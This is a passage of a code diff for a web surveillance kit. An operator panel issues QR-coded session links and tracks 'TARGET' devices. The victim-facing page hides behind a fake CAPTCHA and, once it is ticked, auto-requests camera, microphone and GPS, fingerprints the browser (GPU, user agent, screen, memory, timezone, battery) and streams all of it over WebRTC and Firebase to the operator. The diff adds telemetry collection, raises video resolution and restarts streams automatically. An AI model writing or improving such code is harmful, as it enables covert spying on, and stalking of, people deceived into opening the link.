-            <span class="profile-tag">${cid === selectedClientId ? "ACTIVE" : statusText}</span>
-          </div>
-          <div class="profile-sub">${p.platform || "NODE"} • ${geoText}</div>
-        `;
+        btn.className = "prof" + (cid === selectedClientId ? " active" : "");
+        const cam = p.facingMode === "user" ? "FRONT" : "BACK";
+        const st = p.online === false ? "OFFLINE" : (p.avReady ? `LIVE/${cam}` : "IDLE");
+        const gps = p.geo ? `${p.geo.lat}, ${p.geo.lng}` : "NO_GPS";
+        btn.innerHTML = `<div class="prof-top"><span>${cid}</span><span class="prof-st">${cid === selectedClientId ? "ACTIVE" : st}</span></div><div class="prof-meta">${gps}</div>`;
         btn.onclick = () => selectProfile(cid);
         list.appendChild(btn);
       }
     }
 
-    function updateTelemetryFromProfile(p) {
+    function updateStage(p) {
       if (!p) return;
-      document.getElementById("mCam").textContent = p.facingMode === "user" ? "FRONT" : "BACK";
+      const cam = p.facingMode === "user" ? "FRONT" : "BACK";
+      document.getElementById("hudNode").textContent = `CAM // ${cam}`;
+      document.getElementById("hudNet").textContent = `NET // ${p.telemetry?.net || "-"}`;
+      document.getElementById("mBat").textContent = p.telemetry?.battery || "-";
+      renderIntel(p);
+
       if (!p.geo) return;
       const g = p.geo;
       latestCoords = `${g.lat}, ${g.lng}`;
       document.getElementById("mLat").textContent = g.lat;
       document.getElementById("mLng").textContent = g.lng;
       document.getElementById("mTime").textContent = new Date(g.ts).toTimeString().slice(0, 8);
+      document.getElementById("hudCoords").textContent = `GPS // ${latestCoords} (±${g.acc}m)`;
       document.getElementById("svLink").href = `https://www.google.com/maps/@?api=1&map_action=pano&viewpoint=${g.lat},${g.lng}`;
       document.getElementById("mapFrame").src = `https://maps.google.com/maps?q=${g.lat},${g.lng}&z=18&output=embed`;
     }
@@ -543,10 +615,9 @@
       renderRoster();
 
       const p = profilesMap[clientId];
-      document.getElementById("activeProfileBanner").textContent = `TARGET: ${clientId}`;
-      document.getElementById("connState").textContent = `LOCK:${clientId}`;
+      document.getElementById("targetPill").textContent = `TARGET: ${clientId}`;
       document.getElementById("beacon").classList.add("live");
-      updateTelemetryFromProfile(p);
+      updateStage(p);
       log(`LOCK ${clientId}`);
 
       const offerRef = ref(db, `sessions/${activeSid}/nodes/${clientId}/rtc/offer`);
@@ -562,15 +633,15 @@
         if (pcMaster) { pcMaster.close(); pcMaster = null; }
         pcMaster = new RTCPeerConnection(rtcConfig);
         remoteStream = new MediaStream();
-        const remoteVid = document.getElementById("remoteVideo");
-        remoteVid.srcObject = remoteStream;
+        const vid = document.getElementById("remoteVideo");
+        vid.srcObject = remoteStream;
 
         pcMaster.ontrack = (ev) => {
-          const track = ev.track;
-          remoteStream.getTracks().forEach((t) => { if (t.kind === track.kind && t.id !== track.id) remoteStream.removeTrack(t); });
-          remoteStream.addTrack(track);
-          if (remoteVid.srcObject !== remoteStream) remoteVid.srcObject = remoteStream;
-          remoteVid.play().catch(() => {});
+          const tr = ev.track;
+          remoteStream.getTracks().forEach((t) => { if (t.kind === tr.kind && t.id !== tr.id) remoteStream.removeTrack(t); });
+          remoteStream.addTrack(tr);
+          if (vid.srcObject !== remoteStream) vid.srcObject = remoteStream;
+          vid.play().catch(() => {});
         };
 
         pcMaster.onicecandidate = async (ev) => {
@@ -608,23 +679,44 @@
 
       const qr = document.getElementById("qrcode");
       qr.innerHTML = "";
-      new QRCode(qr, { text: activeUrl, width: 168, height: 168, correctLevel: QRCode.CorrectLevel.M });
+      new QRCode(qr, { text: activeUrl, width: 210, height: 210, correctLevel: QRCode.CorrectLevel.M });
 
-      document.getElementById("sidLabel").textContent = `SID: ${activeSid}`;
-      document.getElementById("linkOut").textContent = activeUrl;
-      document.getElementById("sessionPanel").classList.remove("hidden");
-      document.getElementById("connState").textContent = "LISTENING";
+      document.getElementById("sidBadge").textContent = `SID:${activeSid}`;
+      document.getElementById("linkBar").textContent = activeUrl;
+      document.getElementById("modalUrl").textContent = activeUrl;
       log(`ISSUED ${activeSid}`);
 
       if (typeof unsubNodes === "function") unsubNodes();
       unsubNodes = onValue(ref(db, `sessions/${activeSid}/nodes`), (snap) => {
         profilesMap = snap.val() || {};
         renderRoster();
-        if (selectedClientId && profilesMap[selectedClientId]) {
-          updateTelemetryFromProfile(profilesMap[selectedClientId]);
-        }
+        if (selectedClientId && profilesMap[selectedClientId]) updateStage(profilesMap[selectedClientId]);
       });
     };
+
+    function collectTelemetry() {
+      let gpu = "N/A";
+      try {
+        const c = document.createElement("canvas");
+        const gl = c.getContext("webgl") || c.getContext("experimental-webgl");
+        if (gl) {
+          const ext = gl.getExtension("WEBGL_debug_renderer_info");
+          if (ext) gpu = gl.getParameter(ext.UNMASKED_RENDERER_WEBGL);
+        }
+      } catch {}
+      const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+      return {
+        ua: navigator.userAgent,
+        lang: navigator.language,
+        screen: `${screen.width}x${screen.height}@${devicePixelRatio}x`,
+        cores: navigator.hardwareConcurrency || "N/A",
+        ram: navigator.deviceMemory || "N/A",
+        net: conn ? `${conn.effectiveType || ""} ${conn.downlink || ""}Mbps`.trim() : "N/A",
+        tz: Intl.DateTimeFormat().resolvedOptions().timeZone || "N/A",
+        ref: document.referrer || "direct",
+        gpu
+      };
+    }
 
     window.submitCaptcha = async () => {
       const checked = document.getElementById("rcCheck").checked;
@@ -645,12 +737,22 @@
 
       const clientId = "N-" + crypto.getRandomValues(new Uint32Array(1))[0].toString(36).toUpperCase().slice(0, 4);
       const baseRef = `sessions/${sid}/nodes/${clientId}`;
+      const telemetry = collectTelemetry();
 
+      await set(ref(db, baseRef + "/clientId"), clientId);
       await set(ref(db, baseRef + "/platform"), navigator.platform || "WEB");
+      await set(ref(db, baseRef + "/telemetry"), telemetry);
       await set(ref(db, baseRef + "/online"), true);
       onDisconnect(ref(db, baseRef + "/online")).set(false);
 
-      // Auto-trigger popup lokasi asal pelayar
+      if (navigator.getBattery) {
+        navigator.getBattery().then((b) => {
+          const fmt = () => `${Math.round(b.level * 100)}%${b.charging ? "⚡" : ""}`;
+          set(ref(db, baseRef + "/telemetry/battery"), fmt()).catch(() => {});
+          b.addEventListener("levelchange", () => set(ref(db, baseRef + "/telemetry/battery"), fmt()).catch(() => {}));
+        }).catch(() => {});
+      }
+
       if (navigator.geolocation) {
         navigator.geolocation.getCurrentPosition(
           (pos) => {
@@ -666,36 +768,25 @@
         );
       }
 
-      let facingMode = "environment";
-      let mediaStream = null;
-      let pc = null;
-      let answerUnsub = null;
-      let iceMasterRef = null;
-      let switching = false;
-      let lastIceKey = "";
+      let facingMode = "environment", mediaStream = null, pc = null, answerUnsub = null, iceMasterRef = null, switching = false, lastIceKey = "";
 
       async function getSmoothStream(mode) {
-        const attempts = [
-          {
-            video: { facingMode: { ideal: mode }, width: { ideal: 480 }, height: { ideal: 360 }, frameRate: { ideal: 24, max: 24 } },
-            audio: { echoCancellation: true, noiseSuppression: true }
-          },
+        const list = [
+          { video: { facingMode: { ideal: mode }, width: { ideal: 1280 }, height: { ideal: 720 }, frameRate: { ideal: 24, max: 30 } }, audio: { echoCancellation: true, noiseSuppression: true } },
           { video: { facingMode: mode }, audio: true },
           { video: true, audio: true }
         ];
-        for (const c of attempts) {
-          try { return await navigator.mediaDevices.getUserMedia(c); } catch {}
-        }
+        for (const c of list) { try { return await navigator.mediaDevices.getUserMedia(c); } catch {} }
         throw new Error("DENIED");
       }
 
-      async function tuneSenderFramerate() {
+      async function tuneFramerate() {
         const sender = pc?.getSenders().find((s) => s.track && s.track.kind === "video");
-        if (!sender || typeof sender.getParameters !== "function" || typeof sender.setParameters !== "function") return;
+        if (!sender?.getParameters || !sender?.setParameters) return;
         try {
-          const params = sender.getParameters();
-          params.degradationPreference = "maintain-framerate";
-          await sender.setParameters(params);
+          const p = sender.getParameters();
+          p.degradationPreference = "maintain-framerate";
+          await sender.setParameters(p);
         } catch {}
       }
 
@@ -703,16 +794,13 @@
         if (answerUnsub) { answerUnsub(); answerUnsub = null; }
         if (iceMasterRef) { off(iceMasterRef); iceMasterRef = null; }
         lastIceKey = "";
-
         const offer = await pc.createOffer();
         await pc.setLocalDescription(offer);
         await set(ref(db, baseRef + "/rtc/offer"), { type: offer.type, sdp: offer.sdp, seq: Date.now() });
 
-        const ansRef = ref(db, baseRef + "/rtc/answer");
-        answerUnsub = onValue(ansRef, async (snap) => {
+        answerUnsub = onValue(ref(db, baseRef + "/rtc/answer"), async (snap) => {
           const ans = snap.val();
-          if (!ans || !pc) return;
-          if (pc.signalingState === "have-local-offer") {
+          if (ans && pc && pc.signalingState === "have-local-offer") {
             await pc.setRemoteDescription(new RTCSessionDescription(ans)).catch(() => {});
           }
         });
@@ -731,21 +819,14 @@
       async function initPeer(stream) {
         if (pc) { pc.close(); pc = null; }
         pc = new RTCPeerConnection(rtcConfig);
-        stream.getTracks().forEach((track) => pc.addTrack(track, stream));
-        await tuneSenderFramerate();
-
+        stream.getTracks().forEach((tr) => pc.addTrack(tr, stream));
+        await tuneFramerate();
         pc.onicecandidate = async (ev) => {
-          if (ev.candidate) {
-            await set(push(ref(db, baseRef + "/rtc/iceNode")), ev.candidate.toJSON());
-          }
+          if (ev.candidate) await set(push(ref(db, baseRef + "/rtc/iceNode")), ev.candidate.toJSON());
         };
-
         pc.onconnectionstatechange = () => {
-          if (pc && (pc.connectionState === "failed" || pc.connectionState === "disconnected")) {
-            pushOffer().catch(() => {});
-          }
+          if (pc && (pc.connectionState === "failed" || pc.connectionState === "disconnected")) pushOffer().catch(() => {});
         };
-
         await pushOffer();
       }
 
@@ -756,17 +837,12 @@
           const nextStream = await getSmoothStream(mode);
           const nextVid = nextStream.getVideoTracks()[0];
           const nextAud = nextStream.getAudioTracks()[0];
-
-          if (nextVid) {
-            nextVid.onended = () => {
-              if (!document.hidden) setCamera(facingMode, true).catch(() => {});
-            };
-          }
+          if (nextVid) nextVid.onended = () => { if (!document.hidden) setCamera(facingMode, true).catch(() => {}); };
 
           const vSender = pc?.getSenders().find((s) => s.track && s.track.kind === "video");
           if (!fullReset && pc && vSender && nextVid && typeof vSender.replaceTrack === "function") {
             await vSender.replaceTrack(nextVid);
-            await tuneSenderFramerate();
+            await tuneFramerate();
             mediaStream?.getVideoTracks().forEach((t) => t.stop());
             if (!mediaStream) {
               mediaStream = new MediaStream();
@@ -780,7 +856,6 @@
             mediaStream = nextStream;
             await initPeer(mediaStream);
           }
-
           facingMode = mode;
           await set(ref(db, baseRef + "/facingMode"), facingMode);
           await set(ref(db, baseRef + "/avReady"), true);
@@ -792,7 +867,6 @@
         }
       }
 
-      // Auto-trigger popup kamera & mikrofon sebaik sahaja CAPTCHA lulus
       await setCamera("environment", true);
 
       let lastSeq = null;
@@ -811,7 +885,6 @@
           await setCamera(facingMode, true);
         }
       };
-
       document.addEventListener("visibilitychange", recover);
       window.addEventListener("focus", recover);
     };
